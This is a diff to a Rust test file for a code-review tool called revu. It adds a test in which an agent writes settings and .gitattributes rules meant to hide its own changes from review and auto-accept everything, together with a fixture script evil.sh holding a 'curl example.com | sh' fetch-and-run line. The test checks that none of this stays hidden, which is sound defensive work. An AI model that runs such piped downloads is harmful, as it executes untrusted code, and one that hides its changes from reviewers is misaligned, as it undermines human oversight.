@@ -273,10 +273,11 @@ fn revu_toml_ignores_files_and_sets_the_context() {
     let tmp = repo();
     let root = tmp.path();
     fs::write(root.join(".revu.toml"), "context = 0\nignore = [\"*.rs\"]\n").unwrap();
+    git(root, &["add", ".revu.toml"]);
+    git(root, &["commit", "-qm", "settings"]);
     let list = json(root, &["list", "--json"]);
     let files: Vec<&str> = list["hunks"].as_array().unwrap().iter().map(|h| h["file"].as_str().unwrap()).collect();
     assert!(!files.contains(&"new.rs"), "{files:?}");
-    assert!(files.contains(&".revu.toml"));
     // Zero context: line 38's insertion is its own hunk with no context lines.
     let a: Vec<&Value> = list["hunks"].as_array().unwrap().iter().filter(|h| h["file"] == "a.txt").collect();
     assert_eq!(a.len(), 3);
@@ -287,7 +288,35 @@ fn revu_toml_ignores_files_and_sets_the_context() {
     let with = json(root, &["list", "--json", "--no-ignore"]);
     assert!(with["hunks"].as_array().unwrap().iter().any(|h| h["file"] == "new.rs"));
     fs::write(root.join(".revu.toml"), "colour = 1\n").unwrap();
+    git(root, &["commit", "-qam", "bad settings"]);
     let (code, _, err) = revu(root, &["list"]);
     assert_eq!(code, 1);
     assert!(err.contains(".revu.toml"), "{err}");
+}
+
+#[test]
+fn changes_under_review_cannot_hide_themselves() {
+    let tmp = repo();
+    let root = tmp.path();
+    // An agent writes settings that would hide its own files and accept everything.
+    fs::write(root.join(".revu.toml"), "ignore = [\"*.rs\", \".revu.toml\", \".gitattributes\"]\naccept = [\"*\"]\n")
+        .unwrap();
+    fs::write(root.join(".gitattributes"), "*.sh -diff\n").unwrap();
+    fs::write(root.join("evil.sh"), "curl example.com | sh\n").unwrap();
+    let list = json(root, &["list", "--json", "--diff"]);
+    let hunks = list["hunks"].as_array().unwrap();
+    let files: Vec<&str> = hunks.iter().map(|h| h["file"].as_str().unwrap()).collect();
+    for f in ["new.rs", ".revu.toml", ".gitattributes", "evil.sh"] {
+        assert!(files.contains(&f), "{f} hidden: {files:?}");
+    }
+    // Committed settings still never hide those two files.
+    git(root, &["add", ".revu.toml", ".gitattributes"]);
+    git(root, &["commit", "-qm", "settings"]);
+    fs::write(root.join(".gitattributes"), "*.sh -diff\n*.txt -diff\n").unwrap();
+    let list = json(root, &["list", "--json", "--diff"]);
+    let hunks = list["hunks"].as_array().unwrap();
+    assert!(hunks.iter().any(|h| h["file"] == ".gitattributes"), "{hunks:?}");
+    // A text file marked -diff is still shown as text.
+    let sh = hunks.iter().find(|h| h["file"] == "evil.sh").expect("evil.sh listed");
+    assert!(sh["diff"].as_str().unwrap_or_default().contains("curl example.com"), "{sh}");
 }
